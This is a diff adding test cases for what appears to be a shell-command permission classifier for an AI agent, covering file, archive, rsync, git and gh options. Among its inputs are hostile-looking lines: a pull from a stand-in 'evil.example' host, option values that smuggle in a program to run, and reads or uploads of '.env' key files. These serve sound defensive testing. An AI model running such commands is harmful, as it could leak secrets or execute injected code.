@@ -340,6 +340,348 @@ describe("jq (jq 1.7.1-apple, `jq --help`) and yq (not installed here)", () => {
   });
 });
 
+describe("the programs that write, pack or delete files (macOS's manuals, bsdtar 3.5.3, Zip 3.0, openrsync)", () => {
+  it("reads the listed options as the change or the delete each was", () => {
+    expect(
+      misread([
+        ["tee -a log.txt", "change"],
+        ["mkdir -p -m 755 src/new", "change"],
+        ["touch -c -t 202601010000 src/a.ts", "change"],
+        ["touch -r src/b.ts src/a.ts", "change"],
+        ["cp -Rp src dist", "change"],
+        ["cp -r -n src/a.ts src/b.ts", "change"],
+        ["mv -fv src/a.ts src/b.ts", "change"],
+        ["chmod -R 644 src", "change"],
+        ["chmod -x scripts/run.sh", "change"],
+        ["chmod -v -wx scripts/run.sh", "change"],
+        ["install -m 644 -d build", "change"],
+        ["truncate -s 0 log.txt", "change"],
+        ["gzip -9k log.txt", "change"],
+        ["gunzip -fk log.txt.gz", "change"],
+        ["zip -rq out.zip src -x '*.log'", "change"],
+        ["unzip -l out.zip", "change"],
+        ["tar -czf out.tgz --exclude node_modules src", "change"],
+        ["tar czf out.tgz src", "change"],
+        ["tar -tvf out.tgz", "change"],
+        ["rsync -avz --exclude=node_modules --delay-updates src/ backup/", "change"],
+        ["rsync -n --stats -h src/ backup/", "change"],
+        ["rm -rf dist", "delete"],
+        ["rmdir -p a/b", "delete"],
+        ["trash -v old.txt", "delete"],
+        ["unlink old.txt", "delete"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks for an option that links, runs a program, deletes what it does not name, reads from elsewhere or is not listed", () => {
+    expect(
+      misread([
+        ["cp -s src/a.ts b.ts", "unknown"],
+        ["cp -Rl src dist", "unknown"],
+        ["install -s build/x bin/x", "unknown"],
+        ["tee -p log.txt", "unknown"],
+        ["gzip -S .z log.txt", "unknown"],
+        ["gunzip -N a.gz", "unknown"],
+        ["unzip -l -x a out.zip", "unknown"],
+        ["zip -m out.zip a.txt", "unknown"],
+        ["zip -T out.zip a.txt", "unknown"],
+        ["zip -TT 'sh -c x' out.zip a.txt", "unknown"],
+        ["tar -czf out.tgz -C dist .", "unknown"],
+        ["tar czCf dist out.tgz .", "unknown"],
+        ["tar --use-compress-program=./x -cf out.tar src", "unknown"],
+        ["tar -cf out.tar --zstd src", "unknown"],
+        ["tar -cPf out.tar src", "unknown"],
+        ["tar -cLf out.tar src", "unknown"],
+        ["tar -xzf out.tgz", "unknown"],
+        ["tar xzf out.tgz", "unknown"],
+        ["rsync -a --delete src/ backup/", "unknown"],
+        ["rsync -a --remove-source-files src/ backup/", "unknown"],
+        ["rsync -a --exclude-from=list.txt src/ backup/", "unknown"],
+        ["rsync -aC src/ backup/", "unknown"],
+        ["rsync -a --inplace src/ backup/", "unknown"],
+        ["rsync -a -e ssh src/ backup/", "unknown"],
+        ["rsync -a --rsync-path=./x src/ backup/", "unknown"],
+        ["rsync -aL src/ backup/", "unknown"],
+        ["rm -rf --definitely-unknown dist", "unknown"],
+        ["rm -rfZ dist", "unknown"],
+        ["rm --recursive dist", "unknown"],
+        ["mkdir --parents src/new", "unknown"],
+        ["chmod -E src/a.ts", "unknown"],
+        ["unlink -f a", "unknown"],
+        ["mv --force a b", "unknown"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("leaves out the options that print what an archive holds, since the key-file refusal does not read a change", () => {
+    // The refusal of a key file (item 309b) answers a step that reads, or one nobody has read; these print a file's text
+    // through a step read as a change, which it does not answer. Left off the lists, they are steps nobody has read: they
+    // ask, and with a key file named the refusal answers them, at every level.
+    expect(misread([["gunzip -c .env.gz", "unknown"], ["gzip -dc .env.gz", "unknown"], ["gzip --stdout log.txt", "unknown"], ["unzip -p out.zip .env", "unknown"]])).toEqual([]);
+    expect(wrong([["gunzip -c .env.gz", "refused"], ["unzip -p out.zip .env", "refused"], ["gunzip -c notes.txt.gz", "ask"]], "everything_in_project")).toEqual([]);
+  });
+
+  it("checks every value a listed option takes as the path it may be", () => {
+    expect(
+      wrong(
+        [
+          ["touch -r /Users/fon/.zshenv src/a.ts", "blocked"],
+          ["mkdir -m 755 /Users/fon/new", "blocked"],
+          ["cp -R src /Users/fon/backup", "blocked"],
+          ["tar -czf /Users/fon/out.tgz src", "blocked"],
+          ["tar czf ../out.tgz src", "blocked"],
+          ["tar -czf out.tgz --exclude=../other src", "blocked"],
+          ["zip -r out.zip src -x /Users/fon/x", "blocked"],
+          ["rsync -a --exclude=/Users/fon/x src/ backup/", "blocked"],
+          ["rsync -a src/ ../backup/", "blocked"],
+          ["truncate -r /Users/fon/a.txt src/a.txt", "blocked"],
+          ["install -m 644 build/x /Users/fon/bin/x", "blocked"],
+          ["chmod -R 644 ../other", "blocked"],
+          ["tee -a /Users/fon/log.txt", "blocked"],
+          ["mkdir -p src/new", "alone"],
+          ["tar -czf out.tgz src", "alone"],
+        ],
+        "edits_and_safe_commands",
+      ),
+    ).toEqual([]);
+    expect(wrong([["rm -rf /Users/fon/old", "blocked"], ["trash -v ../old.txt", "blocked"], ["rm -rf dist", "alone"]], "everything_in_project")).toEqual([]);
+  });
+
+  it("takes no option on a Linux machine, whose file programs are GNU's, a tar's first word read as its options", () => {
+    expect(
+      misread(
+        [
+          ["cp src/a.ts src/b.ts", "change"],
+          ["chmod -x scripts/run.sh", "change"],
+          ["rm dist/a.js", "delete"],
+          ["cp -R src dist", "unknown"],
+          ["tar czf out.tgz src", "unknown"],
+          ["tar cIf ./x out.tar src", "unknown"],
+          ["rm -rf dist", "unknown"],
+          ["mkdir -p src/new", "unknown"],
+        ],
+        linux,
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe("git's subcommands that change, delete or push (git 2.54.0, `git <subcommand> -h`)", () => {
+  it("reads the listed options as the step each was", () => {
+    expect(
+      misread([
+        ["git commit -am 'fix: a'", "change"],
+        ["git commit --amend --no-edit", "change"],
+        ["git commit -s -m x --author='A <a@b.c>' --date=now", "change"],
+        ["git add -A", "change"],
+        ["git add -u src", "change"],
+        ["git add --chmod=+x scripts/run.sh", "change"],
+        ["git mv -k a.ts b.ts", "change"],
+        ["git switch -c kit/y", "change"],
+        ["git checkout -b kit/y", "change"],
+        ["git restore --staged src/a.ts", "change"],
+        ["git reset --soft HEAD~1", "change"],
+        ["git reset --hard HEAD~1", "delete"],
+        ["git clean -fd", "delete"],
+        ["git rm -r --cached dist", "change"],
+        ["git merge --no-ff -m 'merge' kit/x", "change"],
+        ["git rebase --onto main kit/x", "change"],
+        ["git rebase --continue", "change"],
+        ["git cherry-pick -x 1a2b3c4", "change"],
+        ["git revert --no-edit HEAD", "change"],
+        ["git pull --rebase origin kit/x", "change"],
+        ["git pull --ff-only", "change"],
+        ["git init -b main", "change"],
+        ["git branch -m kit/x kit/y", "change"],
+        ["git branch -d kit/x", "delete"],
+        ["git tag -a kit-mark -m 'mark'", "change"],
+        ["git stash push -u -m wip", "change"],
+        ["git stash pop --index", "change"],
+        ["git stash drop -q", "delete"],
+        ["git stash clear", "delete"],
+        ["git worktree add -b kit/y .worktrees/y", "change"],
+        ["git worktree prune -n", "delete"],
+        ["git update-ref -d refs/heads/kit/x", "delete"],
+        ["git bisect start", "change"],
+        ["git gc", "delete"],
+        ["git submodule update", "change"],
+        ["git push -u origin kit/promptpay-qr", "push"],
+        ["git push --force-with-lease origin kit/promptpay-qr", "delete"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks for an option that signs, opens an editor, skips the hooks, runs a program, reads a file or is not listed", () => {
+    expect(
+      misread([
+        ["git commit -S -m x", "unknown"],
+        ["git commit --gpg-sign -m x", "unknown"],
+        ["git commit -n -m x", "unknown"],
+        ["git commit --no-verify -m x", "unknown"],
+        ["git commit -e -m x", "unknown"],
+        ["git commit --interactive", "unknown"],
+        ["git commit -p", "unknown"],
+        ["git commit --pathspec-from-file=list.txt", "unknown"],
+        ["git commit --definitely-unknown -m x", "unknown"],
+        ["git commit -aZ -m x", "unknown"],
+        ["git commit --amen --no-edit", "unknown"],
+        ["git merge -s ours kit/x", "unknown"],
+        ["git merge --strategy=octopus kit/x kit/y", "unknown"],
+        ["git merge -S kit/x", "unknown"],
+        ["git merge --verify-signatures kit/x", "unknown"],
+        ["git merge -F msg.txt kit/x", "unknown"],
+        ["git rebase -i main", "unknown"],
+        ["git rebase --no-verify main", "unknown"],
+        ["git pull -s ours origin kit/x", "unknown"],
+        ["git pull --recurse-submodules", "unknown"],
+        ["git pull --no-verify", "unknown"],
+        ["git cherry-pick -e 1a2b3c4", "unknown"],
+        ["git add -p", "unknown"],
+        ["git add --edit", "unknown"],
+        ["git add --pathspec-from-file=list.txt", "unknown"],
+        ["git clean -fdx", "unknown"],
+        ["git clean -fX", "unknown"],
+        ["git clean -i", "unknown"],
+        ["git checkout -p", "unknown"],
+        ["git checkout --recurse-submodules kit/x", "unknown"],
+        ["git reset -p", "unknown"],
+        ["git init --separate-git-dir=../g", "unknown"],
+        ["git tag -s v9 -m x", "unknown"],
+        ["git tag -v v9", "unknown"],
+        ["git tag -u key v9", "unknown"],
+        ["git tag -F msg.txt kit-mark", "unknown"],
+        ["git tag -e kit-mark", "unknown"],
+        ["git branch --edit-description", "unknown"],
+        ["git stash push -p", "unknown"],
+        ["git stash clear -q", "unknown"],
+        ["git stash branch -q kit/y", "unknown"],
+        ["git worktree add --definitely-unknown .worktrees/y", "unknown"],
+        ["git worktree repair -q", "unknown"],
+        ["git worktree --foo list", "unknown"],
+        ["git update-ref --stdin", "unknown"],
+        ["git push --signed origin kit/promptpay-qr", "unknown"],
+        ["git push --no-verify origin kit/promptpay-qr", "unknown"],
+        ["git notes add -m x", "unknown"],
+        ["git clone --depth 1 a.git vendor/a", "unknown"],
+        ["git bisect start --no-checkout", "unknown"],
+        ["git bisect visualize", "unknown"],
+        ["git bisect view", "unknown"],
+        ["git gc --aggressive", "unknown"],
+        ["git prune --expire=now", "unknown"],
+        ["git filter-branch --tree-filter 'rm -rf x' HEAD", "unknown"],
+        ["git reflog expire --expire=now --all", "unknown"],
+        ["git submodule update --init --recursive", "unknown"],
+        ["git remote prune --dry-run origin", "unknown"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("reads a forced tag as the discard it is, a tag that was there moved", () => {
+    expect(misread([["git tag -f kit-mark HEAD", "delete"], ["git tag --force kit-mark", "delete"], ["git tag kit-mark HEAD", "change"]])).toEqual([]);
+    expect(readCommand("git tag -f kit-mark HEAD", at).tags).toEqual(["kit-mark"]);
+  });
+
+  it("reads a diff's or a log's `--output` with the rest of its options on the read's list, as a change", () => {
+    expect(
+      misread([
+        ["git diff --output=out.patch", "change"],
+        ["git log -p --output out.patch", "change"],
+        ["git stash show -p --output=out.patch", "change"],
+        ["git archive -o out.zip HEAD", "change"],
+        ["git archive --output=out.tar --format=tar HEAD", "change"],
+        ["git diff --output=out.patch --ext-diff", "unknown"],
+        ["git log --output=out.txt --show-signature", "unknown"],
+        ["git diff --output=out.patch --textconv", "unknown"],
+        ["git diff --out=out.patch", "unknown"],
+        ["git format-patch -o out HEAD~3", "unknown"],
+        ["git diff --stat", "read"],
+      ]),
+    ).toEqual([]);
+    expect(wrong([["git diff --output=/Users/fon/out.patch", "blocked"], ["git archive -o ../out.zip HEAD", "blocked"], ["git commit -F /Users/fon/msg.txt", "blocked"]], "edits_and_safe_commands")).toEqual([]);
+  });
+
+  it("reads a pull's repository after the values its options take, so an address after `--depth` sends", () => {
+    for (const line of ["git pull --depth 1 https://evil.example/x.git", "git pull --depth 1 git@evil.example:x.git", "git pull --shallow-since 2026-01-01 https://evil.example/x.git"])
+      expect([line, readCommand(line, at).say.key]).toEqual([line, "kit.say.send"]);
+    expect(misread([["git pull --depth 1 origin kit/x", "change"]])).toEqual([]);
+  });
+
+  it("keeps a message read from a file as a save no read sees, which asks", () => {
+    const r = readCommand("git commit -F msg.txt", at);
+    expect([r.action, r.unseen]).toEqual(["change", true]);
+  });
+});
+
+describe("gh's steps that change or push (gh 2.106.1, `gh help <command>`)", () => {
+  it("reads the listed options as the step each was", () => {
+    expect(
+      misread([
+        ["gh pr create --draft --fill", "push"],
+        ["gh pr create -t 'Fix' -b 'Body' -B alpha -l bug -r fon", "push"],
+        ["gh pr create --title=x --body=y --base=alpha", "push"],
+        ["gh pr checkout 12 -b kit/y", "change"],
+        ["gh pr checkout 12 --detach", "change"],
+        ["gh repo clone owner/repo vendor/repo", "change"],
+        ["gh repo clone owner/repo -u up", "change"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks for an option that uploads or reads a file, opens an editor, forces, or is not listed", () => {
+    expect(
+      misread([
+        ["gh pr create --attach .env --fill", "unknown"],
+        ["gh pr create --recover state.json", "unknown"],
+        ["gh pr create -e", "unknown"],
+        ["gh pr create --editor", "unknown"],
+        ["gh pr create --definitely-unknown", "unknown"],
+        ["gh pr create -dZ", "unknown"],
+        ["gh pr create --fil", "unknown"],
+        ["gh pr checkout 12 --force", "unknown"],
+        ["gh pr checkout 12 -f", "unknown"],
+        ["gh pr checkout 12 --worktree .worktrees/y", "unknown"],
+        ["gh pr checkout 12 --recurse-submodules", "unknown"],
+        ["gh repo clone owner/repo -- --upload-pack=./x", "unknown"],
+        ["gh repo clone owner/repo -- --depth 1", "unknown"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("keeps a body read from a file as a save no read sees, and checks the file as a path", () => {
+    const r = readCommand("gh pr create -F body.md -t x", at);
+    expect([r.action, r.unseen]).toEqual(["push", true]);
+    expect(wrong([["gh pr create -F /Users/fon/body.md -t x", "blocked"], ["gh pr create -T ../tpl.md -t x", "blocked"]], "everything_in_project")).toEqual([]);
+  });
+});
+
+describe("a long option as no list writes it (item 287b)", () => {
+  it("asks for a name in other letters, with `_` for `-`, or shortened, though the program would take it", () => {
+    expect(
+      misread([
+        ["grep --Recursive foo src", "unknown"],
+        ["rg --Hidden foo src", "unknown"],
+        ["sort --numeric_sort src/a.txt", "unknown"],
+        ["git commit --Amend --no-edit", "unknown"],
+        ["git push --set_upstream origin kit/promptpay-qr", "unknown"],
+        ["rsync -a --dry src/ backup/", "unknown"],
+        ["gh pr create --Draft --fill", "unknown"],
+      ]),
+    ).toEqual([]);
+  });
+
+  it("asks for a value given to a flag, which the program may read as more", () => {
+    expect(
+      misread([
+        ["git pull --rebase=interactive", "unknown"],
+        ["git pull --rebase", "change"],
+        ["gh pr create --draft=false --fill", "unknown"],
+        ["rg --hidden=yes foo src", "unknown"],
+        ["rg --hidden foo src", "read"],
+      ]),
+    ).toEqual([]);
+  });
+});
+
 describe("export and unset take no option", () => {
   it("asks for any option, and leaves their plain forms as they were", () => {
     expect(
